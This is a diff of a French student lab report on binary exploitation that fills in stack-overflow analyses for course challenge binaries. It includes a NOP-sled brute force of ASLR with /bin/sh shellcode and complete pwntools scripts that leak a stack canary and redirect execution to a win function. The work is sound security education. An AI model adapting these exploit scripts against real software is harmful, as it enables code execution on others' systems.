@@ -1,200 +1,68 @@
-# SLB 2026 - Laboratoire 2 « exploits » - Rapport
+---
+title: "HEIG-VD - SLB"
+subtitle: "Rapport Labo 2 « exploits »"
+author:
+  - "Groupe : B1"
+  - "Khelfi Amine"
+  - "Ledda Anthony"
+  - "Mikhail Shashkov"
+date: "15.12.2026"
+highlight-style: pygments
+output: pdf_document
+geometry: margin=1.5cm
+toc: yes
+header-includes:
+  - \usepackage[margins=raggedright]{floatrow}
+  - \usepackage{pagecolor}
+  - \usepackage{xcolor}
+  - \usepackage{framed}
+  - \usepackage{fvextra}
+  - \definecolor{codefg}{HTML}{e8e8e8}
+  - \definecolor{codebg}{HTML}{1e1e1e}
+  - \definecolor{linenum}{HTML}{858585}
+  - \definecolor{diffadd}{HTML}{4ec94e}
+  - \definecolor{diffdel}{HTML}{ff6b6b}
+  - \definecolor{diffhunk}{HTML}{6cb6ff}
+  - \definecolor{bashcyan}{HTML}{56b6c2}
+  - \definecolor{bashgold}{HTML}{e5c07b}
 
-**Groupe :** B1  **Classe (A/B) :** B
-**Membres :** Anthony Ledda - Amine Khelfi - Mikhail Shashkov
-**Date :** ___________
+  - \renewenvironment{Shaded}{\begin{snugshade}}{\end{snugshade}}
+  - \definecolor{shadecolor}{HTML}{1e1e1e}
+  - \renewcommand{\theFancyVerbLine}{\textcolor{linenum}{\scriptsize\arabic{FancyVerbLine}}}
+  - \renewcommand{\FancyVerbFormatLine}[1]{\color{codefg}#1}
+  - \DefineVerbatimEnvironment{Highlighting}{Verbatim}{numbers=left,numbersep=8pt,xleftmargin=18pt,breaklines,breakanywhere,breaknonspaceingroup,commandchars=\\\{\},formatcom=\color{codefg}}
 
-
-> Légende : `[...]` = à compléter · `![Fig. X](...)` = capture à insérer, valeur clé encadrée en rouge et référencée dans le texte.
-
+  - \renewcommand{\VariableTok}[1]{\textcolor{diffadd}{#1}}
+  - \renewcommand{\StringTok}[1]{\textcolor{diffdel}{#1}}
+  - \renewcommand{\DataTypeTok}[1]{\textcolor{diffhunk}{#1}}
+  - \renewcommand{\KeywordTok}[1]{\textcolor{bashcyan}{#1}}
+  - \renewcommand{\BuiltInTok}[1]{\textcolor{bashgold}{#1}}
+  - \renewcommand{\ExtensionTok}[1]{\textcolor{codefg}{#1}}
+  - \renewcommand{\ControlFlowTok}[1]{\textcolor{bashcyan}{#1}} 
+  - \renewcommand{\FunctionTok}[1]{\textcolor{bashcyan}{#1}}
 ---
 
-## Table des matières
+\newpage
 
-- Partie 1 - Linux (entraînement, non évalué)
-- Partie 2 - Windows (entraînement, non évalué)
-- **Partie 3 - Défenses (évalué)**
-  - 3.1 chall3 (64 bits)
-  - 3.2 chall4 (32 bits)
-  - 3.3 chall5 (32 bits)
-- Annexes - sources
-
----
-
-# Partie 1 - Linux (non rendu)
-
-## 1.1 chall1 (32 bits)
-
-### Question 1.1.1 - Référence à `win`
-- Fonction qui référence `win` : `[...]`
-- Comment (pointeur de fonction / adresse stockée dans `[...]`) : `[...]`
-- Condition d'exécution : `[...]`
-- Fonction qui fait réellement l'appel : `[...]` (instruction `[call ...]` à `0x[...]`)
-
-![Fig. 1.1 - Ghidra, références à win](img/1_1_xrefs_win.png)
-
-### Question 1.1.2 - Vulnérabilité
-`[...]`
-
-### Manipulation 1.1.1 - Adresses et positions
-| Élément | Adresse / offset |
-|---|---|
-| `win` | `0x[...]` |
-| buffer `[nom]` | `ebp-0x[...]` |
-| `[variable pointeur]` | `ebp-0x[...]` |
-| `[variable condition]` | `ebp-0x[...]` |
-
-### Question 1.1.3 - Stack frame
-| Adresse | Contenu | Valeur |
-|---|---|---|
-| `ebp+0x8` | arg1 | `[...]` |
-| `ebp+0x4` | saved EIP | `[...]` |
-| `ebp` | saved EBP | `[...]` |
-| `ebp-0x[...]` | `[...]` | `[...]` |
-| `ebp-0x[...]` | `[...]` | `[...]` |
-
-### Manipulation 1.1.2 - Exploitation
-![Fig. 1.2 - Arrivée dans win](img/1_1_win.png)
-
-### Question 1.1.4 - Payload
-| # | Octets | Taille | Rôle |
-|---|---|---|---|
-| 1 | `"A" * [N]` | `[N]` | `[...]` |
-| 2 | `p32(0x[...])` | 4 | `[...]` |
-
----
-
-## 1.2 chall2.32 et chall2.64
-
-### Question 1.2.1 - Référence à `win`, rôle, conditions
-`[...]`
-
-### Question 1.2.2 - Vulnérabilité permettant d'appeler `win`
-`[...]`
-
-### Manipulation 1.2.1 - Adresses et positions
-| Élément | chall2.32 | chall2.64 |
-|---|---|---|
-| `win` | `0x[...]` | `0x[...]` |
-| buffer `[nom]` | `ebp-0x[...]` | `rbp-0x[...]` |
-| `[...]` | `[...]` | `[...]` |
-| offset buffer → saved EIP/RIP | `[...]` | `[...]` |
-
-### Question 1.2.3 - Stack frame (avant `leave`, données `inChall2_001.dat`)
-**chall2.32**
-
-| Adresse | Contenu | Valeur typée | Mot hex |
-|---|---|---|---|
-| `0x[...]` | `[...]` | `[...]` | `[...]` |
-
-**chall2.64**
-
-| Adresse | Contenu | Valeur typée | Mot hex |
-|---|---|---|---|
-| `0x[...]` | `[...]` | `[...]` | `[...]` |
-
-![Fig. 1.3 - x/32wx $esp avant leave](img/1_2_frame32.png)
-![Fig. 1.4 - x/32gx $rsp avant leave](img/1_2_frame64.png)
-
-### Manipulation 1.2.2 - ret2win
-![Fig. 1.5 - win chall2.32](img/1_2_win32.png)
-![Fig. 1.6 - win chall2.64](img/1_2_win64.png)
-
-### Question 1.2.4 - Payloads ret2win
-| Binaire | # | Octets | Taille | Rôle |
-|---|---|---|---|---|
-| chall2.32 | 1 | `[...]` | `[...]` | `[...]` |
-| chall2.64 | 1 | `[...]` | `[...]` | `[...]` |
-
-### Question 1.2.5 - Flags
-- chall2.32 : `[...]`
-- chall2.64 : `[...]`
-
-### Question 1.2.6 - Vulnérabilité pour le shellcode, choix du shellcode
-- Vulnérabilité : `[...]`
-- chall2.32 → `[bash_shellcode.c | lsla_shellcode.c]`, car `[...]`
-- chall2.64 → `[...]`, car `[...]`
-
-### Manipulation 1.2.3 - Shellcode via GDB
-![Fig. 1.7](img/1_2_sc_gdb32.png)
-![Fig. 1.8](img/1_2_sc_gdb64.png)
-
-### Question 1.2.7 - Payloads shellcode (GDB)
-| Binaire | # | Octets | Taille | Rôle |
-|---|---|---|---|---|
-| chall2.32 | 1 | NOP sled | `[...]` | `[...]` |
-| | 2 | shellcode | `[...]` | `[...]` |
-| | 3 | padding | `[...]` | `[...]` |
-| | 4 | `p32(0x[...])` | 4 | `[...]` |
-| chall2.64 | ... | `[...]` | `[...]` | `[...]` |
-
-### Question 1.2.8 - Vulnérabilité pour exploiter sans GDB
-`[...]`
-
-### Manipulation 1.2.4 - Shellcode sans GDB
-![Fig. 1.9](img/1_2_sc_nogdb.png)
-
-### Question 1.2.9 - Payload sans GDB
-| # | Octets | Taille | Rôle |
-|---|---|---|---|
-| 1 | `[...]` | `[...]` | `[...]` |
-
----
-
-# Partie 2 - Windows (non rendu)
-
-## 2.1 MediaCoder 0.7.5.4795
-
-### Manipulation 2.1.1 / 2.1.2 - Crash et analyse Immunity
-![Fig. 2.1 - Registres au crash](img/2_1_crash.png)
-
-### Question 2.1.1 - EIP et ESP
-- EIP = `0x[...]`, provient de `[...]`
-- ESP = `0x[...]`, pointe sur `[...]`, car `[...]`
-
-### Manipulation 2.1.3 - EIP = BBBB, [ESP] = CCCC
-![Fig. 2.2](img/2_1_bbbb_cccc.png)
-
-### Question 2.1.2 - Payload BBBB/CCCC
-| # | Octets | Taille | Rôle |
-|---|---|---|---|
-| 1 | `"A" * [X]` | `[X]` | `[...]` |
-| 2 | `"BBBB"` | 4 | `[...]` |
-| 3 | `[...]` | `[...]` | `[...]` |
-| 4 | `"CCCC"` | 4 | `[...]` |
-
-### Manipulation 2.1.4 - calc.exe
-![Fig. 2.3](img/2_1_calc.png)
-
-### Question 2.1.3 - Mécanisme abusé
-`[...]`
-
-### Question 2.1.4 - Payload calc.exe
-| Élément | Rôle | Valeur | Obtenue comment | Utilisée comment par le programme |
-|---|---|---|---|---|
-| Padding | `[...]` | `[...]` | `[...]` | `[...]` |
-| Adresse de retour | `[...]` | `0x[...]` | `[...]` | `[...]` |
-| NOP | `[...]` | `[...]` | `[...]` | `[...]` |
-| Shellcode | `[...]` | winexecCalcShellcode.c | `[...]` | `[...]` |
-
----
-
-# Partie 3 - Défenses (évaluée)
+# Partie 3 - Défenses
 
 ## 3.1 chall3 (64 bits, ASLR actif)
 
 ### Manipulation 3.1.1 - Analyse Ghidra
-![Fig. 3.1 - Liste des fonctions chall3 vs chall2](img/3_1_functions.png)
+
+![Liste des fonctions chall3 vs chall2](img/3_1_functions.png)
 
 ### Question 3.1.1 - Nouvelles fonctions
+
 | Fonction | Adresse | Apport fonctionnel |
-|---|---|---|
+| --- | --- | --- |
 | `[...]` | `0x[...]` | `[...]` |
 | `[...]` | `0x[...]` | `[...]` |
 
 ### Question 3.1.2 - Protections
+
 | Protection | État | Preuve |
-|---|---|---|
+| --- | --- | --- |
 | Canary | `[actif/inactif]` | `[...]` |
 | NX | `[...]` | `[...]` |
 | PIE | `[...]` | `[...]` |
@@ -203,22 +71,26 @@
 | FORTIFY | `[...]` | `[...]` |
 
 Effet sur le code de la fonction vulnérable (chall2 vs chall3) :
+
 - Prologue : `[...]`
 - Épilogue : `[...]`
 - Réordonnancement des variables locales : `[...]`
 
-![Fig. 3.2 - Disassembly comparé](img/3_1_canary_asm.png)
+![Disassembly comparé](img/3_1_canary_asm.png)
 
 ### Question 3.1.3 - Stratégie contre ASLR + protections, outil
+
 - Fuite du canary : `[...]`
 - Fuite d'une adresse de pile : `[...]`
 - Calcul de l'adresse du buffer : `buf = [fuite] - 0x[delta]`
 - Outil : `[pwntools]`, parce que `[...]`
 
 ### Manipulation 3.1.2 - Shell avec bash_shellcode64.c
-![Fig. 3.3 - Shell obtenu, ASLR actif](img/3_1_shell.png)
+
+![Shell obtenu, ASLR actif](img/3_1_shell.png)
 
 ### Question 3.1.4 - Payloads
+
 **Payload 1 - fuite**
 
 | # | Octets | Taille | Rôle |
@@ -230,7 +102,7 @@ Objectif : `[...]`
 **Payload 2 - exploitation**
 
 | # | Octets | Taille | Rôle |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | 1 | NOP sled | `[...]` | `[...]` |
 | 2 | shellcode64 | `[...]` | `[...]` |
 | 3 | padding | `[...]` | `[...]` |
@@ -245,14 +117,15 @@ Objectif : `[...]`
 `[...]`
 
 ### Question 3.1.5 - Script
+
 Fichier : `exploit_chall3.py` (annexe A)
 
 | Lignes | Rôle |
-|---|---|
+| --- | --- |
 | `[l.X]` | `[...]` |
 | `[l.X–Y]` | `[...]` |
 
----
+\newpage
 
 ## 3.2 chall4 (32 bits, brute force ASLR)
 
@@ -307,7 +180,7 @@ contrôle de taille, puis l'affiche avec `puts`.
 Stack frame de `bufferSample` :
 
 | Adresse | Contenu | Taille |
-|---|---|---|
+| --- | --- | --- |
 | `ebp+0x8` | arg1 : pointeur vers `argv[1]` | 4 |
 | `ebp+0x4` | saved EIP (`0x080491dd`, retour dans `main`) | 4 |
 | `ebp` | saved EBP | 4 |
@@ -364,7 +237,7 @@ buffer, et l'adresse de retour pointe au milieu du sled.
 Payload (1040 octets, passé en `argv[1]`) :
 
 | # | Octets | Taille | Rôle |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | 1 | `\x90` × 976 | 976 | NOP sled : atterrir n'importe où dedans mène au shellcode |
 | 2 | `bash_shellcode32.c` | 28 | `execve("/bin//sh", NULL, NULL)` puis `exit` |
 | 3 | `B` × 32 | 32 | espace de sécurité : le shellcode fait des `push` qui écrivent sous ESP (vers saved EIP) ; sans cet espace, ils écraseraient la fin du shellcode |
@@ -426,7 +299,7 @@ Fichiers : `common.py` (fonction `probe`) et `median_chall4.py` (annexe B).
 `common.py` :
 
 | Lignes | Rôle |
-|---|---|
+| --- | --- |
 | 3 | chemin absolu du binaire, identique sous GDB et lors des vraies exécutions (même argv[0], donc même position de pile) |
 | 4–5 | offset buffer → saved EIP (1036) et adresse du `call strcpy` |
 | 6–9 | lecture du shellcode depuis `bash_shellcode32.c` (le fichier le contient deux fois, on garde une seule copie de 28 octets) |
@@ -437,7 +310,7 @@ Fichiers : `common.py` (fonction `probe`) et `median_chall4.py` (annexe B).
 `median_chall4.py` :
 
 | Lignes | Rôle |
-|---|---|
+| --- | --- |
 | 3–4 | mode (argv ou env) et nombre d'échantillons |
 | 5 | environnement : vide en mode argv, variable `EGG` en mode env |
 | 6 | argument de 1040 octets, même longueur que le payload (la longueur de argv décale la pile) |
@@ -483,6 +356,7 @@ de temps.
 ### Question 3.2.6 - Optimisation du payload
 
 Optimisations :
+
 - **NOP sled le plus long possible** : le sled occupe 976 des 1040 octets du payload. Il ne
   reste que le shellcode (28 octets), l'espace de sécurité de 32 octets pour les `push` du
   shellcode et l'adresse de retour. Il suffit que l'adresse de retour tombe n'importe où
@@ -494,6 +368,7 @@ Optimisations :
   décalage entre la mesure et l'exécution réelle est nul.
 
 Réduction de l'espace à bruteforcer :
+
 - Sans sled, il faudrait tomber sur l'adresse exacte du shellcode : 1 position sur
   524 288, soit ~524 000 essais en moyenne (≈ 17 heures à 8,6 essais/s).
 - Avec le sled de 976 octets : 61 positions sur 524 288, soit ~8600 essais en moyenne.
@@ -553,7 +428,7 @@ d'environnement (128 Ko). On utilise un sled de 130 000 octets, 133 fois plus lo
 celui de 3.2.3. L'argument ne contient plus que le padding et l'adresse de retour.
 
 | Méthode | Taille du sled | Probabilité par essai | Essais attendus | Essais mesurés | Durée |
-|---|---|---|---|---|---|
+| --- | --- | --- | --- | --- | --- |
 | argv | 976 o | ≈ 1/8600 | ≈ 8600 | 3086 | 358 s |
 | env | 130 000 o | ≈ 1/65 | ≈ 65 | 88 | 10,5 s |
 
@@ -587,16 +462,17 @@ En 64 bits, la pile est randomisée sur une plage environ 2000 fois plus grande 
 de 16 Go au lieu de 8 Mo). La même attaque demanderait de l'ordre de 10^5 essais au lieu
 de 65, et les adresses contiennent des octets `\x00`, ce qui complique leur passage par
 `argv` et `strcpy`. On contourne alors plutôt l'ASLR par une fuite d'adresse (comme dans
-chall3) que par brute force.
----
+chall3) que par brute force
+
+\newpage
 
 ## 3.3 chall5 (32 bits)
 
-Fichier `flag` créé : `MERCI`
+Fichier `flag` créé : `Ceci est le flag`
 
 ### Manipulation 3.3.1 - checksec
 
-![Fig. 3.9 - checksec chall5](img/3_3_1.png)
+![checksec chall5](img/3_3_1.png)
 
 ### Question 3.3.1 - Protections actives
 
@@ -605,7 +481,7 @@ Le canary est actif.
 ### Question 3.3.2 - Stack frame de `secure_login`
 
 | Adresse | Contenu | Taille | Remarque |
-   |---|---|---|---|
+   | --- | --- | --- | --- |
    | `ebp+0x8` | - | - | aucun argument (`secure_login(void)`) |
    | `ebp+0x4` (`0xffffd30c`) | saved EIP | 4 | `0x08048a76` - retour dans `main` |
    | `ebp` (`0xffffd308`) | saved EBP | 4 | EBP de `main` |
@@ -624,11 +500,11 @@ Le canary est actif.
   le contenu du fichier `flag`.
 - Vulnérabilité : un buffer overflow via `secure_copy`, qui recopie la saisie jusqu'au `'\n'` sans limite de taille dans `buff1` (504B) / `buff2` (500B).
 
+\newpage
+
 ### Manipulation 3.3.2 - Stack smashing naïf
 
-![Fig. 3.10 - *** stack smashing detected ***](img/3_3_2.png)
-
-![alt text](image.png)
+![*** stack smashing detected ***](img/3_3_2.png){height=250px}
 
 ### Question 3.3.4 - Payload
 
@@ -639,7 +515,7 @@ io.sendlineafter(b"Alice : ", payload)
 ```
 
 | # | Octets | Taille | Rôle |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | 1 | `A` | 1024 | Charge d'écrasement |
 | 2 | `p32(win)` | 4 | Charge malveillante pour remplacer `saved EIP` |
 | 3 | `\n` | 1 | Pour stopper la copie dans `secure_copy` |
@@ -650,68 +526,228 @@ Objectif : L'objectif est d'écraser `saved EIP` par l'adresse de la fonction `w
 
 - Valeur : Le canary
 - Vulnérabilité(s) : Le programme le fuite lui-même via `printf("Password for user %s : ", username)`. C'est la faille de fuite d'information (over-read) : `secure_copy` ne termine pas `username` par `\0`, donc `%s` continue de lire la pile.
+- Le payload de fuite fait 505 octets = 500 (username) + 4 (local_14) + 1 (écrase l'octet nul bas du canary).
+- Reconstruction : `canary = u32(b"\x00" + 3_octets_fuités)`.
+
+\newpage
 
 ### Manipulation 3.3.3 - Fuite puis réutilisation sur une 2e exécution
-![Fig. 3.11 - Exécution 1 : fuite](img/3_3_leak_run1.png)
-![Fig. 3.12 - Exécution 2 : tentative](img/3_3_run2.png)
+
+**Fuite :**
+
+```bash
+python3 -c 'import sys; sys.stdout.buffer.write(b"A"*505 + b"\n")' | ./chall5 > output.bin
+xxd output.bin | tail
+```
+
+![Exécution 1 : fuite du canary](img/3_3_3_1.png){height=250px}
+
+En mémoire, le canary est donc 00 83 0b 40 (l'octet bas réel est toujours 0x00), soit en little-endian : `0x400b8300`
+
+**Tentative :**
+
+Script pour création du payload.
+
+```python
+from pwn import *
+exe = context.binary = ELF('./chall5')
+
+win = exe.symbols["win"]
+canary = 0x400b8300
+
+# depuis username : canary à l'offset 504, saved EIP à 520
+payload  = b"A" * 504
+payload += p32(canary)
+payload += b"B" * 12
+payload += p32(win)       # win
+open("tentative.in","wb").write(payload + b"\n")
+```
+
+Exécution avec pwndbg et utilisation de `tentative.in` en entrée.
+
+![Exécution 2 : tentative](img/3_3_3_2.png){height=250px}
+
+\newpage
 
 ### Question 3.3.6 - Payloads
+
 **Payload fuite (exécution 1)**
 
 | # | Octets | Taille | Rôle |
 |---|---|---|---|
-| 1 | `[...]` | `[...]` | `[...]` |
+| 1 | `b'A' * 505` | 505 | remplit username (500) + local_14 (4) + écrase l'octet bas du canary (1) pour que `%s` fuit les 3 octets suivants |
 
 **Payload exploitation (exécution 2)**
 
 | # | Octets | Taille | Rôle |
-|---|---|---|---|
-| 1 | `[...]` | `[...]` | `[...]` |
+| --- | --- | --- | --- |
+| 1 | `b'A' * 1008` | 1008 | remplit password (504) + username (500) + local_14 (4) ; amène juste avant le canary (ebp-0xc) |
+| 2 | `p32(canary)` | 4 | réinjecte le canary fuité (offset 1008 depuis username) ; ex. p32(0x400b8300) |
+| 3 | `b'B' * 12` | 12 | padding 4 (ebp-0x8) + saved EDI 4 (ebp-0x4) + saved EBP 4 (ebp) |
+| 4 | `p32(win)` | 4 | écrase le saved EIP (ebp+0x4, offset 1024) avec l'adresse de la fonction win |
 
 ### Question 3.3.7 - `win` exécutée ? Pourquoi ?
-`[...]`
+
+Non la manipulation précédente n'a pas fonctionné car le canary est régénéré à chaque exécution (comme on peut voir dans la Manipulation 3.3.3).
 
 ### Manipulation 3.3.4 - Exploitation dans un seul processus
-![Fig. 3.13 - Arrivée dans win](img/3_3_win.png)
+
+![Écrasement du canary même process](img/3_3_4.png){height=250px}
+
+\newpage
 
 ### Question 3.3.8 - Modifications des payloads
-| Modification | Objectif | Effet sur l'exploit |
-|---|---|---|
-| `[...]` | `[...]` | `[...]` |
+
+**Payload 1 :**
+
+- Modification: Regrouper la fuite et l'exploitation dans le même processus (ne plus relancer le binaire entre les deux)
+- Objectif: Utiliser le canary du processus courant, car il est régénéré à chaque execve
+- Effet sur l'exploit: Le contrôle `[ebp-0xc] == gs:0x14` passe
+
+**Payload 2 :**
+
+- Modification: Après le `username` de fuite de 505 'A', envoyer le payload d'exploitation en mot de passe avec le canary fuité inséré à l'offset 1008
+- Objectif: Le `username` a déjà servi à la fuite et écrasé l'octet bas du canary ; l'overflow depuis `password` réécrit le canary complet (offset 1008) puis le saved EIP (offset 1024)
+- Effet sur l'exploit: Le ret de `secure_login` est censé sauter dans `win`
 
 ### Question 3.3.9 - Script(s)
-Fichier(s) : `exploit_chall5.py` (annexe C)
 
-| Lignes | Rôle |
-|---|---|
-| `[...]` | `[...]` |
+Fichier : `exploit_chall5_intermediaire.py`
+
+Voir le code complet dans l'[Annexe C-1](#annexe-c-1)
 
 ### Question 3.3.10 - Flag affiché ? Sinon pourquoi ?
-`[...]`
+
+Non. Car dans la fonction `win` il y a une autre vérification de canary personalisé `myCanary` avec une valeur en dure `0xdeadbeef`.
 
 ### Manipulation 3.3.5 - Affichage du flag
-![Fig. 3.14 - Flag affiché](img/3_3_flag.png)
+
+![Flag affiché](img/3_3_5.png)
+
+\newpage
 
 ### Question 3.3.11 - Modifications finales
-| Payload | Modification | Objectif | Effet |
-|---|---|---|---|
-| `[...]` | `[...]` | `[...]` | `[...]` |
 
----
+| # |  Modification | Objectif | Effet |
+|---|---|---|---|
+| 1 | `payload  = b'A' * 1004` | déplacer l'offset initial au début de local_14 | permet de restaurer local_14 qui est myCanary |
+| 2 | `payload += p32(0xdeadbeef)` | restaurer myCanary avec la valeur en dure | la vérification dans `win` passe et le flag s'affiche |
+
+Fichier : `exploit_chall5.py`
+
+Voir le code complet dans l'[Annexe C-2](#annexe-c-2)
+
+\newpage
 
 # Annexes - sources
 
 ## Annexe A - `exploit_chall3.py`
+
 ```python
 # [coller le script, lignes numérotées dans le rendu final]
 ```
 
 ## Annexe B - `median_chall4.py`, `brute_argv.py`, `brute_env.py`
+
 ```python
 # [...]
 ```
 
-## Annexe C - `exploit_chall5_leak.py`, `exploit_chall5.py`
+\newpage
+
+## Annexe C - `exploit_chall5_intermediaire.py` {#annexe-c-1}
+
+**exploit_chall5_intermediaire.py :**
+
 ```python
-# [...]
+from pwn import *
+
+# Set up pwntools for the correct architecture
+exe = context.binary = ELF(args.EXE or './chall5')
+
+def start(argv=[], *a, **kw):
+    '''Start the exploit against the target.'''
+    if args.GDB:
+        return gdb.debug([exe.path] + argv, gdbscript=gdbscript, *a, **kw)
+    else:
+        return process([exe.path] + argv, *a, **kw)
+
+io = start()
+win = exe.symbols["win"]
+
+# ---------- 1) fuite du canary ----------
+io.sendlineafter(b'Username : ', b'A' * 505)
+data = io.recvuntil(b' : ')               # on récupère la sortie jusqu'à ' : '
+
+prefix = b'Password for user '
+assert data.startswith(prefix)
+
+body = data[len(prefix):]                 # garder que le username + canary
+assert body.startswith(b'A' * 505)
+
+leak = body[505:-3]                       # enlève les 505 octets + " : "
+if len(leak) < 3:                         # un octet du canary valait 0x00
+   raise SystemExit('fuite incomplète, relancer le process')
+
+canary = u32(b'\x00' + leak[:3])
+log.success(f'canary = {canary:#x}')
+
+# ---------- 2) exploitation, dans le même process ----------
+payload  = b'A' * 1008
+payload += p32(canary)                    # canary restauré
+payload += b'B' * 12                      # padding + saved EDI + saved EBP
+payload += p32(win)                       # saved EIP
+
+io.sendline(payload)
+io.interactive()
+```
+
+\newpage
+
+## Annexe C - `exploit_chall5.py` {#annexe-c-2}
+
+**exploit_chall5.py :**
+
+```python
+from pwn import *
+
+# Set up pwntools for the correct architecture
+exe = context.binary = ELF(args.EXE or './chall5')
+
+def start(argv=[], *a, **kw):
+    '''Start the exploit against the target.'''
+    if args.GDB:
+        return gdb.debug([exe.path] + argv, gdbscript=gdbscript, *a, **kw)
+    else:
+        return process([exe.path] + argv, *a, **kw)
+
+io = start()
+win = exe.symbols["win"]
+
+# ---------- 1) fuite du canary ----------
+io.sendlineafter(b'Username : ', b'A' * 505)
+data = io.recvuntil(b' : ')               # on récupère la sortie jusqu'à ' : '
+
+prefix = b'Password for user '
+assert data.startswith(prefix)
+
+body = data[len(prefix):]                 # garder que le username + canary
+assert body.startswith(b'A' * 505)
+
+leak = body[505:-3]                       # enlève les 505 octets + " : "
+if len(leak) < 3:                         # un octet du canary valait 0x00
+   raise SystemExit('fuite incomplète, relancer le process')
+
+canary = u32(b'\x00' + leak[:3])
+log.success(f'canary = {canary:#x}')
+
+# ---------- 2) exploitation, dans le même process ----------
+payload  = b'A' * 1004
+payload += p32(0xdeadbeef)                # local_14 -> myCanary
+payload += p32(canary)                    # canary restauré
+payload += b'B' * 12                      # padding + saved EDI + saved EBP
+payload += p32(win)                       # saved EIP
+
+io.sendline(payload)
+io.interactive()
 ```
